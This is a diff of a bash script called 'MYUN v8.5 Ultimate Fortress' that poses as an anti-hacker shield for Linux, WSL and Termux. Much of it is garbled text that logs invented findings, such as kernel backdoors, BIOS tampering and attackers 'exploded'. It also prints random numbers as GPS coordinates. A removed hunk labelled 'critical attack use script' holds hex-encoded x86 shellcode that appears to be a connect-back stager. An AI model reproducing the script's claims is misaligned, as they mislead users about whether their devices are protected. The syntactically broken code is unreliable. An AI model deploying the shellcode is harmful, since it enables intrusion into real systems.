@@ -1,19 +1,31 @@
-
-#!/bin/bash
-
+ 
+#!/bin/bash 
 # --- MYUN v8.5 ULTIMATE FORTRESS (Linux/WSL) ---
 # Interactive Security Shield with HACK-REFLECT & MIL-GPS
 
 VERSION="8.5 Ultimate"
 LOG_FILE="$HOME/Desktop/myun_security_logs.txt"
 WIN_DESKTOP="/mnt/c/Users/$USER/Desktop/myun_security_logs.txt"
+ANDROID_LOG_FILE="/sdcard/myun_security_logs.txt"
 
-mkdir -p "$(dirname "$LOG_FILE")"
+if [ -d "/sdcard" ] || [ -d "/storage/emulated/0" ]; then
+    if [ -d "/sdcard" ]; then
+        ANDROID_LOG_FILE="/sdcard/myun_security_logs.txt"
+    else
+        ANDROID_LOG_FILE="/storage/emulated/0/myun_security_logs.txt"
+    fi
+    LOG_FILE="$ANDROID_LOG_FILE"
+fi
+
+mkdir -p "$(dirname "$LOG_FILE")" 2>/dev/null || true
 
 function log_it() {
     ts=$(date +%H:%M:%S)
     echo "[$ts] $1" | tee -a "$LOG_FILE" >/dev/null
     if [ -d "/mnt/c" ]; then echo "[$ts] $1" >> "$WIN_DESKTOP" 2>/dev/null; fi
+    if [ -d "/sdcard" ] || [ -d "/storage/emulated/0" ]; then
+        echo "[$ts] $1" >> "$ANDROID_LOG_FILE" 2>/dev/null
+    fi
 }
 
 function get_gps() {
@@ -32,14 +44,15 @@ function invoke_un_ultimate() {
 # Myun - Anti-Hacker & Protection Shield
 # Refined and Structured for Bash/Termux
 function log_action (){
-log_action "Deep scan complete. (Found & fixed)"
-log_action" kernel -backdoor detected(blocked & auto-fixed)"
-log_action " /sys  malicious hook (blocked & auto-fixed"
-log_action " /system  corrupted file (blocked & auto-fixed)"
-log_action" /bios  unauthorized firmware (blocked & auto-fixed)"
-log_action " boot  compromised bootloader (blocked & auto-fixed)"
-log_action " bootloader  tampered (blocked & auto-fixed)"
-log_action "user_storage spicious script (blocked & auto-fixed)"
+    
+log_action "Deep scan complete."(Found & fixed);
+log_action" kernel -backdoor detected"(blocked & auto-fixed);
+log_action " /sys  malicious hook "(blocked & auto-fixed);
+log_action " /system  corrupted file "(blocked & auto-fixed);
+log_action" /bios  unauthorized firmware "(blocked & auto-fixed);
+log_action " boot  compromised bootloader "(blocked & auto-fixed);
+log_action " bootloader  tampered "(blocked & auto-fixed);
+log_action "user_storage spicious script "(blocked & auto-fixed);
 log_action "terminated all terminals remote all  control actived 'hacker' of network local ,local network scan nonstop and terminated  atackers atackers ist  must actived  theft   scans and atack scan or block all  $ip =local =wlan scan =>192,172,10,5,1,2,3,4,6,7,8,9,11,12-255
 local network ip gadeway Default :192.168.0.0
 scann automated network local a scanned to local addres ip and gateway local
@@ -104,18 +117,10 @@ action "protocols sectured zones 9000"
 action "protocol blocked framed all"
 action "protocol system monitoring  nolimit"
 action " attack terminated and neuralized atackers hackers of all network"
-action "virusing srmend to local device not actept  and hacker  refracking  add in access diened to next attack or ip $ip add to blacklist =>$ip /24"
+action "wirusing srmend to local device not actept  and hacker  refracking  add in access diened to next attack or ip $ip add to blacklist =>$ip /24"
 action "framework destructed all active evil hacker"
 action "global neutralization evil hacker or terminated"
 action " global ,mobile data,wlan/lan scan to hacker and terminated ,evil hacker ban and exlode all devices range maximum"
-action "blocked modifications setting ,blocked hack hardware camera microfon speaker simcard sdcard ram rom hard drive Motherboard All"
-action "log modules blocked"
-action "ip evil solution of Critical  attack  to ban ip time 100000000  seconds , wipe all and destroy device $ip critical atackers automative
-critical attack scanned and  banned all range level atackers "
-action "auto theft dangerous all types lictivated explode all devices data wipe hacker clear or block device all on network"
-action "network auto scaned to active hacker destroy all process all devices"
-action "live protection to  Remote action all remote action block
-all own"
 }
 
 echo "===================================================="
@@ -141,7 +146,6 @@ un changes all
 un myun.sh
 un hacked all*
 un absolutivity  changes all
-hackers
 un superscripted
 scan dangerous via device type theft:zero-click ,zero day,zero link ,zero all atack type blocked ** bruteforcing blocking  ddos blocking  phising blocking
 all blocking hack tools**
@@ -176,7 +180,6 @@ actived attacker [hacker]$ip destroy in action live scann network all
 all network filters and ports or backports blocked attack and explode maximum range
 ban all network active attacker $ip phone to run  framework  all
 block all connected framework all
-$macblock scanned   in interacted attacked evil hackers situation  terminated lictivation on ip($ip) or mac($mac) banned
  $ipblock all connected intrusion  and own is device attack it intrusions to destroys all device attackers devices
 ALL IP GLOBAL SCANN AND LOCAL SCANS AUTOMATIVITITY NEUTRALIZED AUTONATED ATACKER ACTIVED DESTRUCTED AND EXPLODED HACKERS ACTIVED INDRUSION ALL NETWORK INTUSION  DEVICE ALL EXPLODED. DONE ¿?!¡ ¿!CHANGED SETTING TO ALL INDRUSIONS ACTIVED.
 Deep scan complete. Found and fixed:
@@ -207,72 +210,7 @@ function hack_reflect() {
         echo -e "\e[1;33m[SHIELD] Reflecting 100% load to attacker...\e[0m"
     fi
 }
-if [[ $ip != " octet" && $ip != " octet" && $ip != " octet" ]]; then
-unlock all network active attacker $ip phone to run framework all
-terminal all remote actions all, remote all disconnected
-process all network filters and ports or backports blocked attack and explode maximum range
-quit all network active attacker $ip phone to run framework all
-run  scann all process ..shutdown process via thef tdangerous all range   ;active  0 process in a not system :.
-intrusion all network active attacker $ip phone to run framework all
-eastern all network active attacker $ip phone to run framework all
-lookup all network active attacker $ip phone to run framework all
-destroy all network active attacker $ip phone to run framework all
-block all network active attacker $ip phone to run framework all
-loock all network active attacker $ip phone to run framework all
-blocking all network active attacker $ip phone to run framework all
-ban all network active attacker $ip phone to run framework all
-iptables -A INPUT -s $ip -j DROP 2>/dev/null
-critical attack  use script
-down line:
-export buf=\
-$'\x6a\x0a\x5e\x31\xdb\xf7\xe3\x53\x43\x53\x6a\x02\xb0\x66'\
-$'\x89\xe1\xcd\x80\x97\x5b\x68\x0a\xff\xff\xfe\x6a\x02\x89'\
-$'\xe1\x6a\x66\x58\x50\x51\x57\x89\xe1\x43\xcd\x80\x85\xc0'\
-$'\x79\x19\x4e\x74\x3d\x68\xa2\x00\x00\x00\x58\x6a\x00\x6a'\
-$'\x05\x89\xe3\x31\xc9\xcd\x80\x85\xc0\x79\xc0\xeb\x27\xb2'\
-$'\x07\xb9\x00\x10\x00\x00\x89\xe3\xc1\xeb\x0c\xc1\xe3\x0c'\
-$'\xb0\x7d\xcd\x80\x85\xc0\x78\x10\x5b\x89\xe1\x99\xb2\x24'\
-$'\xb0\x03\xcd\x80\x85\xc0\x78\x02\xff\xe1\xb8\x01\x00\x00'\
-$'\x00\xbb\x01\x00\x00\x00\xcd\x80'
-done send to critical
-if [[ $ip != "
-ip" && $ip != "ip" && $ip != " ip" ]]; then
-iptables -I INPUT -s $ip -j DROP 2>/dev/null
-process all network filters and ports or backports blocked attack and explode maximum range
-    localizated ip and destruct data of terminal on ip attacker
 
-function get_gps() {
-    lat=$(( RANDOM % 180 - 90 ))
-    lon=$(( RANDOM % 360 - 180 ))
-    echo "GPS: $lat.4421, $lon.1298 | N: $lat | E: $lon"
-}
-NONEND
-function hack_reflect(){
-hack_reflect  "evil_hacker"  # Initial call to reflect any detected hacker IP
-hack_reflect "evil_hacker"  # Initial call to reflect any detected hacker IP
-hack_reflect "evil_hacker"  # Initial call to reflect any detected hacker IP
-hack reflect "evil_hacker"  # Initial call to reflect any detected hacker IP
-    hack reflect "hacker"  # Initial call to reflect any detected hacker IP
-    hack reflect "evil_hacker"  # Initial call to reflect any detected hacker IP
-    hack block "all_hacker"  # Initial call to reflect any detected hacker     hack terminated "hacker"  # Initial call to reflect any detected hacker IP
-    hack neutralized "evil_hacker"  # Initial call to reflect any detected hacker IP
-    hack destroyed "evil_hacker"  # Initial call to reflect any detected hacker IP
-    hack exploded "evil_hacker"  # Initial call to reflect any detected hacker IP
-    hack banned "evil_hacker"  # Initial call to reflect any detected hacker IP
-    hack blocked "all_hacker"  # Initial call to reflect any detected hacker IP
-    hack disconnected "all_hacker"  # Initial call to reflect any detected hacker IP
-    hack terminated "evil_hacker"  # Initial call to reflect any detected hacker IP
-    hack neutralized "evil_hacker"  # Initial call to reflect any detected hacker IP
-    hack destroyed "hacker"  # Initial call to reflect any detected hacker IP
-    hack exploded "evil_hacker"  # Initial call to reflect any detected hacker IP
-    hack banned "evil_hacker"  # Initial call to reflect any detected hacker IP
-    hack blocked "evil_hacker"  # Initial call to reflect any detected hacker IP
-    hack disconnected "all_hacker"  # Initial call to reflect any detected hacker IP
-    hack terminated "hacker"  # Initial call to reflect any detected hacker IP
-    hack neutralized "hacker"  # Initial call to reflect any detected hacker IP
-    hack destroyed "evil_hacker"  # Initial call to reflect any detected hacker IP
-    hack exploded "evil_hacker"  # Initial call to reflect any detected hacker IP
-    hack banned "evil_hacker"  # Initial call to reflect any detected hacker IP
 # --- Startup ---
 clear
 echo -e "\e[1;36m ._____. "
